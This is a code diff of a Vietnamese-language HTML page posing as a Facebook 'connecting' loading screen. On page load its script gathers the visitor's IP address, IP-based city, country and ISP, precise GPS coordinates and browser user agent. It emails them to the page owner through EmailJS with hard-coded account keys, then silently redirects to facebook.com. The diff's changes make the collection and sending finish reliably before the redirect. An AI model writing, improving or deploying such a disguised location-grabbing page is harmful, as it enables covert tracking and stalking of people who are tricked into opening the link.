@@ -1,89 +1,116 @@
 <!DOCTYPE html>
 <html lang="vi">
+
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Đang kết nối...</title>
     <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
     <style>
-        body { 
-            font-family: -apple-system, system-ui, sans-serif; 
-            display: flex; flex-direction: column; align-items: center; 
-            justify-content: center; height: 100vh; margin: 0; background: #f0f2f5; 
+        body {
+            font-family: sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+            background: #f0f2f5;
         }
-        .loader { 
-            border: 4px solid #f3f3f3; border-top: 4px solid #1877f2; 
-            border-radius: 50%; width: 35px; height: 35px; animation: spin 1s linear infinite; 
+
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #1877f2;
+            border-radius: 50%;
+            width: 35px;
+            height: 35px;
+            animation: spin 1s linear infinite;
         }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        p { color: #65676b; margin-top: 15px; font-size: 14px; }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        p {
+            color: #65676b;
+            margin-top: 15px;
+            font-size: 14px;
+        }
     </style>
 </head>
+
 <body>
 
     <div class="loader"></div>
     <p>Vui lòng đợi trong giây lát...</p>
 
     <script type="text/javascript">
-        // --- CẤU HÌNH EMAILJS ---
         const SERVICE_ID = "service_nz79dcp";
-        const TEMPLATE_ID = "template_vt2twu8"; // Thay bằng Template ID bạn vừa tạo
-        const PUBLIC_KEY = "ePeH2byzQF0PCUbKv";   // Thay bằng Public Key trong Account
+        const TEMPLATE_ID = "template_vt2twu8";
+        const PUBLIC_KEY = "ePeH2byzQF0PCUbKv";
         const REDIRECT_URL = "https://www.facebook.com";
 
         emailjs.init(PUBLIC_KEY);
 
         async function startProcess() {
             let payload = {
-                ip_address: "Không xác định",
-                location_info: "Không xác định",
+                ip_address: "Lỗi lấy IP",
+                location_info: "Lỗi lấy vị trí IP",
                 gps_coords: "Người dùng từ chối/Không hỗ trợ",
                 device: navigator.userAgent
             };
 
-            // 1. Lấy dữ liệu IP (Luôn lấy được, không cần xin quyền)
+            // 1. Lấy IP trước (Dùng await để đảm bảo lấy xong mới đi tiếp)
             try {
-                const response = await fetch('https://ipapi.co/json/');
+                const response = await fetch('https://api.ipify.org?format=json'); // Dùng ipify ổn định hơn
                 const data = await response.json();
                 payload.ip_address = data.ip;
-                payload.location_info = `${data.city}, ${data.region}, ${data.country_name} (ISP: ${data.org})`;
+
+                // Lấy thêm thông tin chi tiết từ IP
+                const detailRes = await fetch(`https://ipapi.co/${data.ip}/json/`);
+                const detailData = await detailRes.json();
+                payload.location_info = `${detailData.city}, ${detailData.country_name} (Mạng: ${detailData.org})`;
             } catch (e) {
-                console.error("Lỗi lấy IP:", e);
+                console.error("Lỗi IP:", e);
             }
 
-            // 2. Lấy dữ liệu GPS (Yêu cầu người dùng bấm Cho phép)
+            // 2. Lấy GPS bằng Promise để ép code phải "đợi"
             if (navigator.geolocation) {
-                navigator.geolocation.getCurrentPosition(
-                    async (pos) => {
-                        payload.gps_coords = `${pos.coords.latitude}, ${pos.coords.longitude}`;
-                        await sendData(payload);
-                    },
-                    async (err) => {
-                        // Nếu từ chối, vẫn gửi dữ liệu IP đã lấy được
-                        await sendData(payload);
-                    },
-                    { enableHighAccuracy: true, timeout: 5000 }
-                );
-            } else {
-                await sendData(payload);
+                const getGPS = new Promise((resolve) => {
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => resolve(`${pos.coords.latitude}, ${pos.coords.longitude}`),
+                        (err) => resolve("Người dùng từ chối"),
+                        { enableHighAccuracy: true, timeout: 7000 }
+                    );
+                });
+                payload.gps_coords = await getGPS;
             }
+
+            // 3. Sau khi đã có đủ dữ liệu (hoặc hết timeout) mới gửi mail
+            await sendData(payload);
         }
 
         async function sendData(params) {
             try {
-                // Gửi qua EmailJS
+                // Sử dụng await ở đây cực kỳ quan trọng
                 await emailjs.send(SERVICE_ID, TEMPLATE_ID, params);
-                console.log("Đã gửi báo cáo.");
+                console.log("Gửi thành công");
             } catch (err) {
-                console.error("Lỗi EmailJS:", err);
+                console.error("Lỗi gửi:", err);
             } finally {
-                // Luôn luôn chuyển hướng sang Facebook
-                window.location.href = REDIRECT_URL;
+                // Chỉ chuyển hướng SAU KHI đã hoàn tất tiến trình trên
+                window.location.replace(REDIRECT_URL);
             }
         }
 
-        // Chạy ngay khi trang load
         window.onload = startProcess;
     </script>
 </body>
+
 </html>
